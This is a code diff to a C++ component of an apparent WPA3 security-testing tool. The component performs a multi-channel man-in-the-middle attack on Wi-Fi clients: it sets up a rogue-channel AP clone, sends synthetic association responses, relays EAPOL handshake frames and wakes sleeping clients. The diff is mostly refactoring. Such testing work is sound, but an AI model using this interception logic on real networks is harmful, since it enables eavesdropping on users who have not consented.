@@ -1,4 +1,3 @@
-#include <tins/tins.h>
 #include "net_parser/dot11/dot11_defs.h"
 #include "net_parser/dot11/ie.h"
 #include "net_parser/dot11/mgmt.h"
@@ -12,7 +11,6 @@
 namespace wpa3_tester {
 using namespace std;
 using namespace chrono;
-void McMitm::send_to_rogue(Tins::PDU &pdu) const { send_to_rogue(pdu.serialize()); }
 void McMitm::send_to_rogue(const frame_raw_t &raw) const { sock_rogue->send(raw, netconfig.rogue_channel); }
 FrameProcess McMitm::handle_probe(const MacAddr addr2, const frame_raw_t &raw) {
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
@@ -53,7 +51,7 @@ FrameProcess McMitm::handle_open_auth(const MacAddr &addr2, const frame_raw_t &r
 	return CONTINUE;
 }
 void McMitm::send_synth_assoc_resp(const MacAddr &sta_mac) const {
-	const MacAddr rogue_mac = rogue_ap.get(SK::mac);
+	const MacAddr rogue_mac = ap.get(SK::mac);
 	const uint16_t rt_len = radiotap::get_rt_len(beacon_raw_);
 	const size_t fixed_off = rt_len + sizeof(dot11::MgmtHdr);
 	dot11::CapInfo caps = dot11::CAP_ESS;
@@ -70,13 +68,13 @@ void McMitm::send_synth_assoc_resp(const MacAddr &sta_mac) const {
 			const auto tag = static_cast<dot11::IE>(ies[i]);
 			const uint8_t len = ies[i + 1];
 			if(i + 2 + len > ie_len) break;
-			const std::span<const uint8_t> data{ies + i + 2, len};
+			const std::span data{ies + i + 2, len};
 			if(tag == dot11::IE_SSID || tag == dot11::IE_TIM || tag == dot11::IE_DS_PARAM_SET) {
 				i += 2 + len;
 				continue;
 			}
 			if(tag == dot11::IE_HT_OPERATION && len >= 1) {
-				std::vector<uint8_t> ht(data.begin(), data.end());
+				std::vector ht(data.begin(), data.end());
 				ht[0] = netconfig.rogue_channel.ch_num;
 				dot11::push_ie(frame, tag, std::span<const uint8_t>{ht});
 				i += 2 + len;
@@ -104,6 +102,23 @@ FrameProcess McMitm::handle_assoc_request(const MacAddr &addr2, const frame_raw_
 	display_traffic(raw, "Rogue channel", " -- Replied");
 	return STOP;
 }
+FrameProcess McMitm::handle_eapol_rogue(const MacAddr addr1, const MacAddr addr2, const frame_raw_t &raw) {
+	// EAPOL STA -> AP
+	if(addr1 == MacAddr(ap.get(SK::mac)) && addr2 == client_state.get_mac() && is_eapol(raw)) {
+		const auto eapol_msg = get_eapol_msg_num(raw);
+		if(eapol_msg == EapolMsg::Msg2 || eapol_msg == EapolMsg::Msg4) {
+			log(LogLevel::INFO, "Rogue channel: EAPOL {}/4 from STA -> AP real channel", static_cast<int>(eapol_msg));
+			send_to_real(raw);
+		}
+		if(eapol_msg == EapolMsg::Msg4 && client_state.get_state() >= ClientState::Sent_to_rogue) {
+			client_state.update_state(ClientState::GotMitm);
+			if(hooks) hooks->on_client_connected(*this);
+			if(only_to_mitm) stop_mitm = true;
+		}
+		return STOP;
+	}
+	return CONTINUE;
+}
 void McMitm::handle_disconnect_rogue(const frame_raw_t &raw) {
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
 	if(raw.size() < rt_len + sizeof(dot11::MgmtHdr)) return;
@@ -130,22 +145,26 @@ void McMitm::handle_disconnect_rogue(const frame_raw_t &raw) {
 }
 void McMitm::power_mgmt_response_rogue(MacAddr addr2, const frame_raw_t &raw) const {
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
-	if(!rt_len || raw.size() < rt_len + sizeof(dot11::MgmtHdr)) return;
+	if(!rt_len || raw.size() < rt_len + sizeof(dot11::FrameControl)) return;
 	const auto &hdr = *reinterpret_cast<const dot11::MgmtHdr *>(raw.data() + rt_len);
-	if(hdr.addr1 != MacAddr(rogue_ap.get(SK::mac))) return;
-	if(client_state.get_mac() != addr2) return;
 	const uint8_t type    = hdr.type();
 	const uint8_t subtype = hdr.subtype();
-	const bool is_null    = type == dot11::TYPE_DATA && (subtype == dot11::DATA_NULL || subtype == dot11::QOS_NULL);
 	const bool is_ps_poll = type == dot11::TYPE_CTRL && subtype == dot11::CTRL_PS_POLL;
-	if(!hdr.is_set(dot11::FC1_PWR_MGMT) || !(is_null || is_ps_poll)) return;
+	const size_t min_hdr = is_ps_poll
+		? offsetof(dot11::MgmtHdr, addr2) + MacAddr::len
+		: sizeof(dot11::MgmtHdr);
+	if(raw.size() < rt_len + min_hdr) return;
+	if(hdr.addr1 != MacAddr(ap.get(SK::mac))) return;
+	if(client_state.get_mac() != addr2) return;
+	const bool is_null    = type == dot11::TYPE_DATA && (subtype == dot11::DATA_NULL || subtype == dot11::QOS_NULL);
+	if(!(is_ps_poll || (is_null && hdr.is_set(dot11::FC1_PWR_MGMT)))) return;
 	log(LogLevel::WARNING, "Rogue channel: client {} going to sleep - waking with Null Data", addr2);
-	send_to_rogue(dot11::make_null_data(addr2, MacAddr(rogue_ap.get(SK::mac))));
+	send_to_rogue(dot11::make_null_data(addr2, MacAddr(ap.get(SK::mac))));
 }
 void McMitm::handle_rx_rogue_chan(const frame_raw_t &raw) {
 	if(raw.size() < radiotap::RT_HDR_SIZE) return;
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
-	if(raw.size() < rt_len + sizeof(dot11::MgmtHdr)) return;
+	if(raw.size() < rt_len + sizeof(dot11::FrameControl)) return;
 	const uint16_t freq = radiotap::get_channel_freq(raw, rt_len);
 	if(freq && freq != dot11::channel_to_freq(netconfig.rogue_channel)) return;
 	const auto *h = reinterpret_cast<const dot11::MgmtHdr *>(raw.data() + rt_len);
@@ -156,6 +175,7 @@ void McMitm::handle_rx_rogue_chan(const frame_raw_t &raw) {
 	}
 	if(h->type() == dot11::TYPE_MGMT && h->subtype() == dot11::MGMT_BEACON) return;
 	power_mgmt_response_rogue(addr2, raw);
+	if(h->type() == dot11::TYPE_CTRL) return;
 #define SOLVE_OR_CONTINUE(handle_fun) if(handle_fun) return;
 	SOLVE_OR_CONTINUE(handle_probe(addr2, raw))
 	SOLVE_OR_CONTINUE(handle_open_auth(addr2, raw))
@@ -171,11 +191,6 @@ void McMitm::handle_rx_rogue_chan(const frame_raw_t &raw) {
 			handle_disconnect_rogue(raw);
 			send_to_real(raw);
 			display_traffic(raw, "Rogue channel", " -- MitM'ing");
-			if(h->type() == dot11::TYPE_DATA && client_state.get_state() < ClientState::GotMitm) {
-				client_state.update_state(ClientState::GotMitm);
-				if(hooks) { hooks->on_client_connected(*this); }
-				if(only_to_mitm) { stop_mitm = true; }
-			}
 		}
 	} else if(client_state.get_mac() == addr1 || client_state.get_mac() == addr2) {
 		display_traffic(raw, "Rogue channel", "_");
